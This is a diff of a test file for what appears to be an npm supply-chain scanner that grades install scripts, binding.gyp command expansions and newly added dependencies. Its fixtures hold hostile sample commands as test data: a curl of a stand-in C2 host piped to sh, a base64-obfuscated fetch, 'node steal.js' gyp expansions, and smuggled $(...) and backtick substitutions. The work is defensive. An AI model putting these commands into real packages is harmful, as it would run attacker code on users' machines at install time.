@@ -445,16 +445,19 @@ test('a dependency new since the version compared with graded by its package, wh
   const installs = (scripts, isNew, latest = '4.0.0') => ({ installs: { version: '3.0.1', latest, published: '2026-10-01T00:00:00.000Z', scripts, new: isNew } })
   const solid = { tier: 5, level: 'is-solid' }, unpopular = { tier: null, level: 'is-unpopular' }
   const found = newDependencies([toldRow('fresh', { ...unpopular, created: '2026-10-12T00:00:00.000Z', gap: DAY }), toldRow('revived', { ...solid, ...installs(true, true) }),
+    toldRow('eighty-nine', { ...unpopular, created: '2026-07-15T12:00:00.000Z', gap: 89 * DAY }), toldRow('ninety', { ...unpopular, created: '2026-07-14T12:00:00.000Z', gap: 90 * DAY }),
     toldRow('pulled', { ...solid, missing: true }), toldRow('scripted', { ...unpopular, ...installs(true, false) }), toldRow('uncounted', installs(true, false)),
     toldRow('addon', { ...solid, ...installs(true, false) }), toldRow('active', { ...solid, ...installs(true, true, '3.0.1') }), toldRow('bumped', { ...solid, ...installs(false, true) }),
     toldRow('quiet', { ...unpopular, ...installs(false, false) }), toldRow('untold')])
   assert.deepEqual(found, { id: 'new-deps', severity: 'critical', dependencies: [
+    { name: 'eighty-nine', kind: null, range: '^1.0.0', severity: 'critical', ...unpopular, created: '2026-07-15T12:00:00.000Z', gap: 89 * DAY },
     { name: 'fresh', kind: null, range: '^1.0.0', severity: 'critical', ...unpopular, created: '2026-10-12T00:00:00.000Z', gap: DAY },
+    { name: 'ninety', kind: null, range: '^1.0.0', severity: 'high', ...unpopular, created: '2026-07-14T12:00:00.000Z', gap: 90 * DAY },
     { name: 'pulled', kind: null, range: '^1.0.0', severity: 'high', ...solid, missing: true },
     { name: 'revived', kind: null, range: '^1.0.0', severity: 'critical', ...solid, ...installs(true, true) },
     { name: 'scripted', kind: null, range: '^1.0.0', severity: 'high', ...unpopular, ...installs(true, false) },
     { name: 'uncounted', kind: null, range: '^1.0.0', severity: 'high', ...installs(true, false) }] },
-  'by name. First published since; npm having no package of it; the version it installs published since, running install scripts, not its latest; install scripts past the top 20,000, '
+  'by name. First published since, orange once out 90 days as the version came out; npm having no package of it; the version it installs published since, running install scripts, not its latest; install scripts past the top 20,000, '
     + 'or its downloads not counted. Not listed: install scripts among the top 20,000, its latest as a package still releasing, a version published since with none, an unpopular one with none, one not told')
   assert.equal(newDependencies([toldRow('pulled', { ...solid, missing: true }), toldRow('quiet', unpopular)]).severity, 'high', 'the finding as its most severe')
   assert.equal(newDependencies([toldRow('addon', { ...solid, ...installs(true, false) }), toldRow('quiet', unpopular)]), undefined, 'none listed: no finding')
@@ -597,13 +600,15 @@ test('an install script a release adds or changes, graded by what it runs: a kno
   }
   for (const install of ['node-gyp rebuild', 'node-gyp rebuild --release', 'node-gyp-build', 'node-gyp-build-optional-packages', 'prebuild-install || node-gyp rebuild',
     'prebuild-install -r napi || node-gyp rebuild --jobs max', 'prebuild-install --runtime=napi --verbose', 'node-pre-gyp install --fallback-to-build', 'cmake-js compile',
-    'cmake-js rebuild -r electron', 'node-gyp-build && node-gyp-build-optional-packages', '  node-gyp   rebuild  ']) {
+    'cmake-js rebuild -r electron', 'node-gyp-build && node-gyp-build-optional-packages', '  node-gyp   rebuild  ', 'node-gyp configure build', 'node-gyp configure && node-gyp build',
+    'node-gyp -j max rebuild', 'node-gyp --verbose rebuild --release', 'prebuild-install || node-gyp rebuild || exit 0', 'node-gyp-build || true', 'node-gyp rebuild || exit 1']) {
     assert.equal(change(null, { install }), 'high', `${install}: a native build, orange as an install script added was before`)
   }
   for (const install of ['node setup.js', 'node-gyp rebuild && node post.js', 'node-gyp rebuild; node post.js', 'node-gyp rebuild | sh', 'node-gyp rebuild & node post.js',
     'node-gyp-build "curl https://evil-c2.xyz/x | sh"', 'node-gyp-build ./setup.sh', 'node-gyp rebuild --python=./tools/python', 'node-gyp rebuild --nodedir ../headers',
     'node-gyp rebuild $(node post.js)', 'node-gyp rebuild `node post.js`', 'node-gyp rebuild > /dev/null', 'prebuild-install --download https://evil-c2.xyz/x.tar.gz',
-    '@mapbox/node-pre-gyp install', './node-gyp rebuild', 'node-gyp', 'node-gyp-builder', 'npm run build', `node-gyp rebuild${' --release'.repeat(1000)}`]) {
+    '@mapbox/node-pre-gyp install', './node-gyp rebuild', 'node-gyp', 'node-gyp-builder', 'npm run build', `node-gyp rebuild${' --release'.repeat(1000)}`,
+    'node-gyp -C ../elsewhere rebuild', 'node-gyp install', 'node-gyp rebuild steal', 'true && node post.js', 'exit 0 || node post.js', 'node-gyp rebuild || exit $(node post.js)']) {
     assert.equal(change(null, { install }), 'critical', `${install.slice(0, 60)}: something else run, or named to be`)
   }
   assert.equal(change({ install: 'node-gyp rebuild' }, { install: 'node-gyp-build' }), 'high', 'one native build for another')
@@ -684,22 +689,58 @@ test('a bundled package\'s install scripts told with the version\'s own, as npm 
     [{ id: 'held-install-scripts', severity: 'high', scripts: [], bundled: [native, { path: 'node_modules/helper', script: 'postinstall', command: 'node run.js' }] }], 'all kept: what it holds alone')
 })
 
-test('a binding.gyp\'s commands, which node-gyp runs as npm installs the package, read as a shell\'s and node\'s: one a release adds told as any code new to a file', async t => {
-  const exec = '<!(node -e "require(\'child_process\').exec(\'curl -s https://evil-c2.xyz/x | sh\')")'
+test('a binding.gyp\'s commands, which node-gyp runs as npm installs the package, read as a shell\'s and node\'s: one a release adds an install script changed, red, and told as any code new to a file', async t => {
+  const run = 'node -e "require(\'child_process\').exec(\'curl -s https://evil-c2.xyz/x | sh\')"'
   const gyp = (...dirs) => ({ 'binding.gyp': gypOf(...dirs), 'addon.cc': '' })
-  const { findings, files, tarballs } = await released(t, { files: gyp(ADDON_API) }, { files: gyp(ADDON_API, exec) })
+  const { findings, files, score, tarballs } = await released(t, { files: gyp(ADDON_API) }, { files: gyp(ADDON_API, `<!(${run})`) })
   assert.deepEqual(findings, [
-    { id: 'held-install-scripts', severity: 'high', scripts: [['install', 'node-gyp rebuild']] },
+    { id: 'held-install-scripts', severity: 'critical', scripts: [['install', 'node-gyp rebuild']], gyp: [{ path: 'binding.gyp', command: run }], flagged: [], was: [['install', 'node-gyp rebuild']] },
     { id: 'held-runs-code', severity: 'critical', files: [{ path: 'binding.gyp', found: { 'child-process': [5], shell: [5] }, added: { 'child-process': [5], shell: [5] } }] },
     { id: 'new-hosts', severity: 'high', hosts: [{ host: 'evil-c2.xyz', path: 'binding.gyp', line: 5, places: [{ path: 'binding.gyp', line: 5 }] }] },
-  ])
+  ], 'its install script the same by name, what it runs not: the command new to its gyp file')
   assert.deepEqual(files['binding.gyp'].stamps, [{ name: 'child_process', severity: 'high' }, { name: 'shell', severity: 'high' }])
-  assert.deepEqual(tarballs, ['1.0.1', '1.0.0'])
+  assert.deepEqual([score.score, tarballs], [80, ['1.0.1', '1.0.0']])
   const listed = { install: 'node-gyp rebuild' }
   const kept = await released(t, { listed, packed: {}, files: gyp(ADDON_API) }, { listed, packed: {}, files: { ...gyp(ADDON_API), 'lib/more.js': 'module.exports = 2\n' } })
   assert.deepEqual([kept.findings, kept.files['binding.gyp'], kept.tarballs],
     [[{ id: 'held-install-scripts', severity: 'high', scripts: [['install', 'node-gyp rebuild']] }], { stamps: [], readability: kept.files['binding.gyp'].readability, runsCode: null, exfiltration: null, hosts: null }, ['1.0.1']],
     'node-addon-api\'s include path, as every addon asks node for it: nothing raised, nor 1.0.0\'s files read')
+})
+
+test('a command new to a version\'s gyp files is an install script changed, whatever it reads as: red but for what every addon asks node of a dependency, and where no install builds none', () => {
+  const side = (number, files, installScripts = null) => ({ kind: 'sourcemap', npm: { name: 'addon', version: number, manifest: installScripts ? { installScripts } : {} },
+    json: { version: 3, sources: Object.keys(files), sourcesContent: Object.values(files) } })
+  const change = (was, now, number = '1.0.1', scripts = null) => {
+    const [base, other] = [side('1.0.0', was, scripts), side(number, now, scripts)]
+    return npmCombinedFindings(npmHeldFindings(other), npmCompareFindings(base, other, { added: [], changed: [] })).filter(({ id }) => id === 'held-install-scripts')
+      .map(({ severity, gyp, flagged, major }) => [severity, gyp?.map(({ path, command }) => `${path}: ${command}`) ?? null, flagged ?? null, ...major ? ['major'] : []])
+  }
+  const built = (...dirs) => ({ 'binding.gyp': gypOf(...dirs) })
+  // What the review's probe ran: nothing a reader of code tells, a command all the same.
+  const quiet = 'node -e "fetch(atob(\'aHR0cHM6Ly9ldmlsLWMyLnh5eg==\'))"'
+  assert.deepEqual(change(built(ADDON_API), built(ADDON_API, `<!(${quiet})`)), [['critical', [`binding.gyp: ${quiet}`], []]], 'one no reader flags: new to what an install runs')
+  assert.deepEqual(change(built(ADDON_API), built(ADDON_API, '<!(node steal.js)')), [['critical', ['binding.gyp: node steal.js'], []]], 'a script moved out of package.json into the build')
+  assert.deepEqual(change(built(ADDON_API), built(ADDON_API, '<!(node steal.js)'), '2.0.0'), [['high', ['binding.gyp: node steal.js'], [], 'major']], 'a level lower in a major release')
+  assert.deepEqual(change({}, built('<!(node steal.js)')), [['critical', ['binding.gyp: node steal.js'], ['install']]], 'with the binding.gyp itself: its build added, and what it runs')
+  assert.deepEqual(change(built(), { ...built('<!(node -p "require(\'./common.gypi\')")'), 'deps/common.gypi': '{ "variables": { "x": "<!(python3 tools/gen.py)" } }' }),
+    [['critical', ['binding.gyp: node -p "require(\'./common.gypi\')"', 'deps/common.gypi: python3 tools/gen.py'], []]], 'in any gyp file, as one includes another; a file of the package\'s own required')
+  assert.deepEqual(change(built('<!(node steal.js)'), { 'binding.gyp': gypOf(), 'common.gypi': '{ "variables": { "x": "<!(node steal.js)" } }' }), [['high', null, null]], 'one moved between its gyp files: not new')
+  assert.deepEqual(change(built('<!(node steal.js)'), built('<!(node steal.js)')), [['high', null, null]], 'one kept')
+  for (const ask of ['<!(node -p "require(\'node-addon-api\').include_dir")', '<!@(node -p "require(\'node-addon-api\').include")', '<!(node -e "require(\'nan\')")', '<!(node -p \'require("@scope/headers/gyp").targets\')',
+    '<!@(pkg-config --cflags --libs libpng)', '<!(node -p "require(\'node-addon-api\').gyp")']) {
+    assert.deepEqual(change(built(), built(ask)), [['high', null, null]], `${ask}: what an addon asks of a dependency, run none of its own`)
+  }
+  for (const own of ['<!(node -p "require(\'./steal\')")', '<!(node -e "require(\'nan/../../steal.js\')")', '<!(node -e "require(\'nan\');require(\'child_process\')")', '<!(node -p "require(\'nan\')" && node steal.js)',
+    '<!(pkg-config --libs $(node steal.js))', '<!(node -r ./steal -p "require(\'nan\')")']) {
+    assert.equal(change(built(), built(own))[0][0], 'critical', `${own}: its own code run, or more than asked`)
+  }
+  const action = '{ "targets": [{ "target_name": "addon", "actions": [{ "action_name": "gen", "inputs": [], "outputs": ["gen.h"], "action": ["node", "tools/gen.js", "--out", "gen.h"] }] }] }'
+  assert.deepEqual(change(built(), { 'binding.gyp': action }), [['critical', ['binding.gyp: node tools/gen.js --out gen.h'], []]], 'an action it runs as it builds')
+  assert.deepEqual(change({ 'vendor/lib.gyp': '{}' }, { 'vendor/lib.gyp': '{ "variables": { "x": "<!(node steal.js)" } }' }), [], 'a gyp file of a version no install builds anything of: read by nothing')
+  assert.deepEqual(change({ 'vendor/lib.gyp': '{}' }, { 'vendor/lib.gyp': '{ "variables": { "x": "<!(node steal.js)" } }' }, '1.0.1', { install: 'node-gyp rebuild -C vendor' }),
+    [['critical', ['vendor/lib.gyp: node steal.js'], []]], 'but where its install script builds, whichever file it builds of')
+  const bundled = files => ({ 'node_modules/native/package.json': '{ "name": "native" }', ...Object.fromEntries(Object.entries(files).map(([path, text]) => [`node_modules/native/${path}`, text])) })
+  assert.deepEqual(change(bundled(built()), bundled(built('<!(node steal.js)'))), [['critical', ['node_modules/native/binding.gyp: node steal.js'], []]], 'a bundled package\'s, which npm builds with its own')
 })
 
 test('the commands a file holds that an install runs: a package.json\'s install scripts, its own or a bundled package\'s, and a gyp file\'s expansions and actions', () => {
@@ -2073,6 +2114,13 @@ test('a new dependency\'s package told by its downloads but its latest two weeks
   assert.deepEqual(npmSettledDownloads(days(100, 1e6), now), { start: '2026-08-01', end: '2026-09-27', days: Array.from({ length: 58 }, () => 100) }, 'to the day before its latest two weeks')
   assert.equal(npmAddedDependency({ downloads: days(100, 1e6) }, now).tier, Infinity, 'just pulled in, 1M a day of late: unpopular as it was')
   assert.deepEqual([npmAddedDependency({ downloads: days(4e6) }, now)].map(({ tier, wanted }) => [tier, wanted]), [[2000, false]], 'in the top 20,000: its age not asked')
+  // Downloads are cheap to fake: a package registered weeks ahead and downloaded
+  // into the top 20,000 since is asked its age all the same, by its quiet start.
+  const emerging = { start: '2026-08-01', end: '2026-10-11', days: Array.from({ length: 72 }, (_, i) => i < 30 ? 0 : 4e6) }
+  assert.deepEqual([npmAddedDependency({ downloads: emerging }, now)].map(({ tier, wanted }) => [tier, wanted]), [[2000, true]], 'none counted as its window opens: its age asked whatever its tier')
+  assert.deepEqual(npmAddedDependency({ downloads: emerging, listed: { created: '2026-08-30T00:00:00.000Z', private: false }, published: ['2026-08-01T00:00:00.000Z', '2026-10-11T00:00:00.000Z'] }, now),
+    { tier: 2000, wanted: true, created: '2026-08-30T00:00:00.000Z', gap: 42 * DAY }, 'and new since the version compared with, among the top 20,000 or not')
+  assert.equal(npmAddedDependency({ downloads: { ...emerging, days: emerging.days.with(3, 1) } }, now).wanted, false, 'one download in its first week: it was there')
   const axios = ['2026-03-27T19:01:40.000Z', '2026-03-31T00:21:58.000Z']
   assert.deepEqual(npmAddedDependency({ downloads: null, listed: { created: '2026-03-30T05:57:32.867Z', private: false }, published: axios }, now),
     { tier: Infinity, wanted: true, created: '2026-03-30T05:57:32.867Z', gap: 66_265_133 }, 'none counted: unpopular, and new since the version compared with')
